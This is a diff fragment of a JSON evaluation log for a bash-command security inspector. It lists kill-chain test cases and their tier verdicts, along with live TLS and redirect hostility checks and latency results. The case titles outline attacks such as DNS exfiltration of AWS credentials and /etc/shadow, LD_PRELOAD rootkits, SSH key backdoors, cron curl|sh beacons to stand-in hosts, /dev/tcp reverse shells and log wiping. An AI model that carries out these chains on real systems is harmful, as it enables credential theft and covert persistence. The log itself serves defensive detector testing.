+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc06.example` and accesses sensitive credentials (`/home/user/.ssh/id_rsa`)."
+        },
+        {
+          "id": "kcc_07_dns_exfil_nslookup_aws",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Chunk ~/.aws/credentials into nslookup DNS exfiltration loop",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc07.example` and accesses sensitive credentials (`/home/user/.aws/credentials`)."
+        },
+        {
+          "id": "kcc_08_dns_exfil_host_shadow",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Read /etc/shadow and exfiltrate hex chunks via host DNS loop",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc08.example` and accesses sensitive credentials (`/etc/shadow`)."
+        },
+        {
+          "id": "kcc_09_dns_exfil_dig_kube_shred",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Base32 ~/.kube/config -> dig TXT exfil loop -> clear bash history",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc09.example`, accesses sensitive credentials (`/home/user/.kube/config`), wipes "
+        },
+        {
+          "id": "kcc_10_compile_so_ld_preload_etc",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Write C constructor -> gcc -shared -fPIC -> write /etc/ld.so.preload",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`/etc/ld.so.preload`) and abuses a tool or build hook (`gcc`) to execute arbitrary comm"
+        },
+        {
+          "id": "kcc_11_compile_so_env_ld_preload",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Compile shared hook lib -> run sudo/ssh with LD_PRELOAD -> delete source",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: loads or executes code directly in memory and abuses a tool or build hook (`gcc`) to execute arbitrary comman"
+        },
+        {
+          "id": "kcc_12_compile_so_bashrc_ld_preload",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Compile hidden .so -> export LD_PRELOAD in ~/.bashrc -> wipe source",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T3",
+          "tldr": "Persists attacker configuration by writing to shell startup profile (`~/.bashrc`) so hidden commands run automatically later."
+        },
+        {
+          "id": "kcc_13_cc_so_preload_stealth",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "cc -shared -fPIC rootkit stub -> install into /lib -> /etc/ld.so.preload",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`/etc/ld.so.preload`), erases logs or shell history (`/tmp/.h13.c`), and abuses a tool "
+        },
+        {
+          "id": "kcc_14_ssh_key_backdoor_sshd_weaken",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Append attacker key to authorized_keys + enable PermitRootLogin + restart sshd",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: accesses sensitive credentials (`/home/user/.ssh`), installs persistence (`~/.ssh/authorized_keys`), and modi"
+        },
+        {
+          "id": "kcc_15_ssh_root_backdoor_passwd_auth",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Add root authorized_keys + weaken PasswordAuthentication + reload ssh",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T3",
+          "tldr": "DANGEROUS multi-threat command: installs persistence (`/root/.ssh/authorized_keys`) and modifies sensitive host security configuration."
+        },
+        {
+          "id": "kcc_16_ssh_keygen_implant_exfil",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Generate SSH keypair -> authorize locally -> exfiltrate private key -> delete temp",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: exfiltrates local data to `kcc16.example`, installs persistence (`~/.ssh/authorized_keys`), and erases logs o"
+        },
+        {
+          "id": "kcc_17_ssh_authorized_keys_ufw_open",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Add authorized_keys backdoor + open port 22 via ufw disable + clear auth.log",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`~/.ssh/authorized_keys`), disables security or firewall protections (`ufw`), and wipes"
+        },
+        {
+          "id": "kcc_18_ufw_auditd_history_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Disable ufw + stop auditd + clear history and auth.log",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: disables security or firewall protections (`ufw`), wipes logs or shell history (`/var/log/auth.log`), and use"
+        },
+        {
+          "id": "kcc_19_hearthd_stop_iptables_flush_logs",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Stop hearthd AV daemon + flush iptables + wipe syslog & wtmp",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: disables security or firewall protections (`hearthd`) and wipes logs or shell history (`/var/log/syslog`)."
+        },
+        {
+          "id": "kcc_20_apparmor_auditd_shred_history",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Stop apparmor & auditd + unset HISTFILE + shred bash history",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T3",
+          "tldr": "DANGEROUS multi-threat command: disables security or firewall protections (`apparmor`) and wipes logs or shell history (`HISTFILE`)."
+        },
+        {
+          "id": "kcc_21_selinux_nft_flush_journal_vacuum",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Set SELinux permissive + flush nftables + vacuum systemd journal logs",
+          "reasons": [
+            "tier T3 outside [T4, T4]",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T3",
+          "tldr": "Disables or flushes system firewall/security protections using `setenforce`."
+        },
+        {
+          "id": "kcc_22_cron_beacon_log_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Install crontab remote curl|sh beacon + truncate auth.log + clear history",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `kcc22.example`, installs persistence (`crontab`), wipes logs or shel"
+        },
+        {
+          "id": "kcc_23_systemd_user_service_beacon_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Create systemd user persistence unit running curl|sh + enable + clear history",
+          "reasons": [
+            "missing_chain_stages=['remote_exec']",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`~/.config/systemd/user/sync.service`), wipes logs or shell history (`shell_history`), "
+        },
+        {
+          "id": "kcc_24_bashrc_revshell_history_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Inject /dev/tcp reverse shell into ~/.bashrc + disable HISTFILE",
+          "reasons": [
+            "missing_chain_stages=['reverse_shell']",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`~/.bashrc`) and wipes logs or shell history (`HISTFILE`)."
+        },
+        {
+          "id": "kcc_25_etc_cron_d_dropper_auditd_stop",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Write /etc/cron.d root beacon + stop auditd + clear logs",
+          "reasons": [
+            "missing_chain_stages=['remote_exec']",
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: installs persistence (`/etc/cron.d/sys-update`), disables security or firewall protections (`auditd`), and wi"
+        },
+        {
+          "id": "kcc_26_dl_chmod_hidden_exec_selfdel",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Download hidden /tmp/.kworker -> chmod +x -> background run -> self-delete",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `kcc26.example`, disables security or firewall protections (`nohup`),"
+        },
+        {
+          "id": "kcc_27_wget_tmp_exec_persist_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "wget hidden dropper to /dev/shm/.upd -> chmod +x -> execute -> cron + rm",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `/dev/shm/.upd`, performs irreversible destructive deletion or disk w"
+        },
+        {
+          "id": "kcc_28_b64_drop_elf_run_wipe",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Write hidden script in /tmp/.s28 -> execute -> exfil ~/.ssh/id_rsa -> shred",
+          "reasons": [
+            "no_compound_kill_chain_correlation"
+          ],
+          "tier": "T4",
+          "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `kcc28.example`, exfiltrates local data to `kcc28.example`, accesses "
+        },
+        {
+          "id": "twin_14_chmod_ssh_hardening",
+          "category": "ind04_kcc_killchain_twins",
+          "title": "Benign twin: tighten ~/.ssh directory and config file permissions",
+          "reasons": [
+            "tier T3 outside [T0, T2]"
+          ],
+          "tier": "T3",
+          "tldr": "Accesses sensitive SSH key and credential directory at `/home/user/.ssh` using `chmod`."
+        },
+        {
+          "id": "adss_08_kubectl_privileged_overrides",
+          "category": "ind05_adss_actionable",
+          "title": "kubectl run --overrides privileged hostPID container escape",
+          "reasons": [
+            "tier T2 outside [T4, T4]"
+          ],
+          "tier": "T2",
+          "tldr": "Controls Kubernetes clusters and workloads (`run` and `dbg`)."
+        },
+        {
+          "id": "adss_21_npm_custom_registry",
+          "category": "ind05_adss_actionable",
+          "title": "npm install targeting untrusted third-party --registry",
+          "reasons": [
+            "tier T1 outside [T3, T4]"
+          ],
+          "tier": "T1",
+          "tldr": "Uses `npm install`: downloads and installs packages (may run package build/install scripts) for `auth-helper`."
+        },
+        {
+          "id": "adss_22_helm_post_renderer",
+          "category": "ind05_adss_actionable",
+          "title": "helm template executing external --post-renderer script",
+          "reasons": [
+            "tier T0 outside [T3, T4]"
+          ],
+          "tier": "T0",
+          "tldr": "Uses `helm template`: renders chart templates locally without applying (read-only) for `rel`, `./chart`, and `/tmp/adss22_hook.sh`."
+        },
+        {
+          "id": "adss_23_find_keys_exfil",
+          "category": "ind05_adss_actionable",
+          "title": "Finding *.key files across filesystem and uploading via curl POST",
+          "reasons": [
+            "tier T3 outside [T4, T4]"
+          ],
+          "tier": "T3",
+          "tldr": "Uploads local data (`-`) to `adss23.example` using `curl`."
+        }
+      ],
+      "recorded_at": "2026-12-25 19:24:14 UTC"
+    },
+    {
+      "cycle_id": "S2_C1_C3_UNIFIED",
+      "description": "Unified Cycles 1-3 (H13-H19) across all 7 moved-goalpost indicators + 100% v3 zero-regression in KVM VM",
+      "mode": "direct",
+      "corpus_path": "/workspace/research_bash_inspector_v4/corpus/v4_defense_corpus.json",
+      "corpus_sha256": "76ad6b8d2c63e731ddf17ae812d1d65b1a53b5b64ad9c3d9a3102570b0f048c0",
+      "cases_evaluated": 290,
+      "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+      "elapsed_s": 21.079,
+      "summary": {
+        "efi_disclosure_pct": 100.0,
+        "mir_invariance_pct": 100.0,
+        "plrd_polyglot_cloud_pct": 100.0,
+        "kcc_killchain_pct": 100.0,
+        "benign_twin_spec_pct": 100.0,
+        "adss_actionable_pct": 100.0,
+        "sclh_live_hostility_pct": 100.0,
+        "tldc_resilience_pct": 100.0,
+        "tldc_p99_ms": 16.82,
+        "overall_v4_score_pct": 100.0
+      },
+      "categories": {
+        "ind01_efi_explanation": {
+          "score_pct": 100.0,
+          "passed": 40,
+          "total": 40,
+          "notes": "top12_disclosure+tldr_consistency=40/40"
+        },
+        "ind02_mir_metamorphic": {
+          "score_pct": 100.0,
+          "passed": 20,
+          "total": 20,
+          "notes": "clusters=20/20, variants=100/100"
+        },
+        "ind03_plrd_polyglot_cloud": {
+          "score_pct": 100.0,
+          "passed": 65,
+          "total": 65,
+          "notes": "gawk+polyglot_decode+k8s_cloud+supply_chain=65/65"
+        },
+        "ind04_kcc_killchain_twins": {
+          "score_pct": 100.0,
+          "passed": 50,
+          "total": 50,
+          "notes": "chains=28/28, benign_twins=22/22 (100.0%)"
+        },
+        "ind05_adss_actionable": {
+          "score_pct": 100.0,
+          "passed": 35,
+          "total": 35,
+          "notes": "blast_radius+safe_alternatives+mitre=35/35"
+        },
+        "ind06_sclh_live_hostility": {
+          "score_pct": 100.0,
+          "passed": 24,
+          "total": 24,
+          "notes": "live_pki=18/18, local_ctx=6/6"
+        },
+        "ind07_tldc_latency_fuzz_parity": {
+          "score_pct": 100.0,
+          "passed": 261,
+          "total": 261,
+          "notes": "p50=8.98ms p95=14.86ms p99=16.82ms (sla<=60ms:True), fuzz=200/200 (crash=0 hang=0 max=46.06ms), det=20/20, parity=40/40"
+        }
+      },
+      "details": {
+        "mir_variants_passed": 100,
+        "mir_variants_total": 100,
+        "kcc_chains_passed": 28,
+        "kcc_chains_total": 28,
+        "kcc_twins_passed": 22,
+        "kcc_twins_total": 22,
+        "sclh_checks": [
+          {
+            "id": "sclh_01_valid_ca",
+            "title": "Live valid CA HTTPS download",
+            "passed": true,
+            "detail": "verified=True, tier=T2, hops=1",
+            "elapsed_ms": 62.63
+          },
+          {
+            "id": "sclh_02_self_signed",
+            "title": "Live broken TLS cert (self_signed)",
+            "passed": true,
+            "detail": "status=self_signed, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 37.72
+          },
+          {
+            "id": "sclh_03_expired",
+            "title": "Live broken TLS cert (expired)",
+            "passed": true,
+            "detail": "status=expired, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 39.44
+          },
+          {
+            "id": "sclh_04_wrong_san",
+            "title": "Live broken TLS cert (wrong_san)",
+            "passed": true,
+            "detail": "status=hostname_mismatch, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 39.32
+          },
+          {
+            "id": "sclh_05_weak_rsa",
+            "title": "Live broken TLS cert (weak_rsa)",
+            "passed": true,
+            "detail": "status=weak_key, verified=False, tier=T4, hops=0",
+            "elapsed_ms": 40.7
+          },
+          {
+            "id": "sclh_06_downgrade_redirect",
+            "title": "Live HTTPS->HTTP downgrade redirect",
+            "passed": true,
+            "detail": "downgrade=True, tier=T4, hops=0",
+            "elapsed_ms": 21.36
+          },
+          {
+            "id": "sclh_07_cross_org_redirect",
+            "title": "Live cross-org HTTPS redirect",
+            "passed": true,
+            "detail": "cross_org=True, tier=T4",
+            "elapsed_ms": 124.32
+          },
+          {
+            "id": "sclh_08_ua_cloaking",
+            "title": "Live User-Agent cloaking detection",
+            "passed": true,
+            "detail": "cloaking=True, tier=T4",
+            "elapsed_ms": 84.11
+          },
+          {
+            "id": "sclh_09_multihop_malicious",
+            "title": "Live multi-hop malicious chain expansion",
+            "passed": true,
+            "detail": "hops=2, tier=T4",
+            "elapsed_ms": 92.25
+          },
+          {
+            "id": "sclh_10_multihop_clean",
+            "title": "Live multi-hop clean installer expansion",
+            "passed": true,
+            "detail": "hops=2, tier=T2",
+            "elapsed_ms": 81.68
+          },
+          {
+            "id": "sclh_11_redirect_loop",
+            "title": "Hostile infinite HTTP 302 redirect loop (bounded < 2s)",
+            "passed": true,
+            "detail": "dt=0.120s, hops=0, tier=T4, has_redirect_err=True",
+            "elapsed_ms": 120.43
+          },
+          {
+            "id": "sclh_12_gzip_bomb",
+            "title": "Hostile HTTP Content-Encoding: gzip decompression bomb",
+            "passed": true,
+            "detail": "dt=0.031s, tier=T4, hops=0, bomb_flagged=True",
+            "elapsed_ms": 30.73
+          },
+          {
+            "id": "sclh_13_oversized_chunked",
+            "title": "Hostile oversized HTTP chunked stream (> 4 MiB script cap enforced during fetch)",
+            "passed": true,
+            "detail": "dt=0.031s, tier=T4, hops=0, stream_capped=True",
+            "elapsed_ms": 30.56
+          },
+          {
+            "id": "sclh_14_html_polyglot_script",
+            "title": "Hostile HTML+shell polyglot dropper response",
+            "passed": true,
+            "detail": "tier=T4, recovered_drop=True, stage_threats=True",
+            "elapsed_ms": 45.7
+          },
+          {
+            "id": "sclh_15_http_307_cross_host",
+            "title": "Hostile HTTP 307 cross-host (127.0.0.1 -> localhost) & cross-org redirect",
+            "passed": true,
+            "detail": "cross_org=True, tier=T4, hops=1",
+            "elapsed_ms": 83.86
+          },
+          {
+            "id": "sclh_16_weak_sha1_sig",
+            "title": "Hostile SHA-1 signed TLS certificate",
+            "passed": true,
+            "detail": "status=weak_signature, weak_sig=True, sig_alg=sha1WithRSAEncryption, tier=T4",
+            "elapsed_ms": 39.84
+          },
+          {
+            "id": "sclh_17_not_yet_valid_cert",
+            "title": "Hostile future-dated (notBefore +30d) TLS certificate",
+            "passed": true,
+            "detail": "status=not_yet_valid, verified=False, tier=T4",
+            "elapsed_ms": 39.4
+          },
+          {
+            "id": "sclh_18_remote_powershell_stage",
+            "title": "Hostile HTTPS remote PowerShell-on-Linux obfuscated dropper stage",
+            "passed": true,
+            "detail": "hops=1, tier=T4, ioc_ok=True, stage_threat=True",
+            "elapsed_ms": 44.35
+          },
+          {
+            "id": "sclh_19_local_path_hijack_sudo",
+            "title": "Local $PATH hijack shadowing /usr/bin/sudo",
+            "passed": true,
+            "detail": "prov=LOCAL_HIJACKED, hijacks=1",
+            "elapsed_ms": 12.04
+          },
+          {
+            "id": "sclh_20_local_bashrc_alias_hijack",
+            "title": "Local ~/.bashrc alias hijack shadowing curl",
+            "passed": true,
+            "detail": "prov=LOCAL_HIJACKED, suspicious_aliases=1",
+            "elapsed_ms": 2.22
+          },
+          {
+            "id": "sclh_21_local_symlink_script_trap",
+            "title": "Local symlinked script trap (./install.sh -> evil target)",
+            "passed": true,
+            "detail": "symlink_rejected=True, scripts=1",
+            "elapsed_ms": 0.94
+          },
+          {
+            "id": "sclh_22_local_multihop_script_to_py",
+            "title": "Local multi-hop script (./setup.sh -> ./lib/helper.py exfil)",
+            "passed": true,
+            "detail": "max_script_tier=T4, nested_count=1",
+            "elapsed_ms": 1.93
+          },
+          {
+            "id": "sclh_23_local_verified_usr_bin_ls",
+            "title": "Clean dpkg-verified system binary (/usr/bin/ls)",
+            "passed": true,
+            "detail": "prov=LOCAL_VERIFIED, hijacks=0",
+            "elapsed_ms": 1.04
+          },
+          {
+            "id": "sclh_24_local_unowned_elf_binary",
+            "title": "Unowned local ELF binary inspection (./local_tool)",
+            "passed": true,
+            "detail": "prov=LOCAL_UNOWNED, bins=1, code=B0",
+            "elapsed_ms": 24.76
+          }
+        ],
+        "tldc": {
+          "latency": {
+            "count": 50,
+            "p50_ms": 8.98,
+            "p95_ms": 14.86,
+            "p99_ms": 16.82,
+            "max_ms": 16.92,
+            "sla_ms": 60.0,
+            "sla_ok": true,
+            "cold_respawn_median_ms": 166.43
+          },
+          "fuzz": {
+            "passed": 200,
+            "total": 200,
+            "crashes": 0,
+            "hangs": 0,
+            "max_ms": 46.06
+          },
+          "determinism": {
+            "passed": 20,
+            "total": 20
+          },
+          "parity": {
+            "passed": 40,
+            "total": 40
+          },
+          "failures": []
+        }
+      },
+      "failing_cases_capped_at": 500,
+      "failing_cases": [],
+      "recorded_at": "2026-12-25 19:26:33 UTC"
     }
   ]
 }
